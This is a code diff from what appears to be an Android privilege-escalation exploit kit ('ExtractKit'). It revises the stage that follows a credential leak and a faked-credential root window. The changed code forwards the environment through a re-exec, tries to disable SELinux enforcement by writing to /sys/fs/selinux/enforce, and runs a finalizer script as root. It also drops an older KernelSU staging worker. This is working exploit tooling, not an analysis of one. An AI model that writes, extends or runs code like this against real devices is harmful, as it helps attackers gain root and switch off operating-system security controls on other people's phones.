@@ -1641,9 +1641,14 @@ static unsigned long long leak_cred(unsigned char *raw,
                 const char *cmode = shell_mode ? "shell" : (g_fake_stage ? "fake" : "verify");
                 char *const av[] = {(char *)"/proc/self/exe", (char *)"wait",
                                     (char *)cmode, NULL};
-                char *const ep[] = {(char *)"PATH=/system/bin:/system/xbin", NULL};
+                // Re-exec is a continuation, not a fresh login.  The parent
+                // receives EXTRACTKIT_98260_PROFILE and the finalizer contract
+                // through its environment; replacing that environment here
+                // used to hide the profile before kbuild_current() and the
+                // finalizer after the uid=0 window.  Carry the exact host env.
+                extern char **environ;
 
-                execve("/proc/self/exe", av, ep);
+                execve("/proc/self/exe", av, environ);
             }
             _exit(127);
         }
@@ -1727,54 +1732,44 @@ static int wait_child_main(const char *mode)
     if (!strcmp(mode, "fake"))
     {
         const char *fin = getenv("EXTRACTKIT_FINALIZE_SH");
-        /* ExtractKit: official fake-cred root window -> permissive -> single
-         * finalizer.  No manager loading happens here. */
-        if (fin && fin[0])
-        {
-            int efd = open("/sys/fs/selinux/enforce", O_WRONLY);
-            char eb = 0;
-            if (efd < 0 || write(efd, "0", 1) != 1 || lseek(efd, 0, SEEK_SET) < 0 ||
-                read(efd, &eb, 1) != 1 || eb != '0')
-            {
-                logf("[-] EK98260 permissive write failed errno=%d\n", errno);
-                if (efd >= 0)
-                    close(efd);
-                _exit(12);
+        int efd, e = -1;
+        char eb = 0;
+
+        /* ExtractKit: uid=0/euid=0 is the only hard privilege gate.  SELinux
+         * may stay enforcing on chains that do not need a policy hole; never
+         * fail the root window because the optional write is unavailable.
+         * The one finalizer is mandatory; no legacy worker or loader lives here. */
+        efd = open("/sys/fs/selinux/enforce", O_RDWR | O_CLOEXEC);
+        if (efd >= 0) {
+            if (read(efd, &eb, 1) != 1)
+                eb = 0;
+            if (eb == '1') {
+                (void)lseek(efd, 0, SEEK_SET);
+                (void)write(efd, "0", 1);
+                if (lseek(efd, 0, SEEK_SET) == 0 && read(efd, &eb, 1) == 1 && eb == '0')
+                    logf("[+] EK98260 optional permissive write applied\n");
+                else {
+                    (void)lseek(efd, 0, SEEK_SET);
+                    if (read(efd, &eb, 1) != 1)
+                        eb = 0;
+                    logf("[*] EK98260 optional permissive write unavailable; continue\n");
+                }
             }
             close(efd);
-            logf("[+] EK98260_ROOT_WINDOW uid=0 euid=0 enforce=0\n");
-            {
-                char *const av[] = {(char *)"sh", (char *)fin, NULL};
-                execve("/system/bin/sh", av, environ);
-            }
-            logf("[-] finalizer exec failed errno=%d\n", errno);
+            if (eb >= '0' && eb <= '1')
+                e = eb - '0';
+        }
+        logf("[+] EK98260_ROOT_WINDOW uid=0 euid=0 enforce=%d\n", e);
+        if (!fin || !fin[0]) {
+            logf("[-] missing EXTRACTKIT_FINALIZE_SH\n");
             _exit(126);
         }
-        char *const envp[] = {
-            (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
-            (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
-            (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
-            NULL};
-        int st = 0;
-        pid_t w;
-
-        (void)write(4, &rep, sizeof(rep));
-        close(4);
-        logf("[fake] child uid=%d euid=%d; forking worker\n",
-             rep.uid, rep.euid);
-        w = fork();
-        if (w == 0)
         {
-            char *const av[] = {(char *)"sh",
-                                (char *)"/data/local/tmp/ksu_stage.sh", NULL};
-
-            execve("/system/bin/sh", av, envp);
-            _exit(127);
+            char *const av[] = {(char *)"sh", (char *)fin, NULL};
+            execve("/system/bin/sh", av, environ);
         }
-        if (w > 0)
-            waitpid(w, &st, 0);
-        logf("[fake] worker exit=%#x\n", st);
-        _exit(0);
+        logf("[-] finalizer exec failed errno=%d\n", errno);
+        _exit(126);
     }
 
     /*
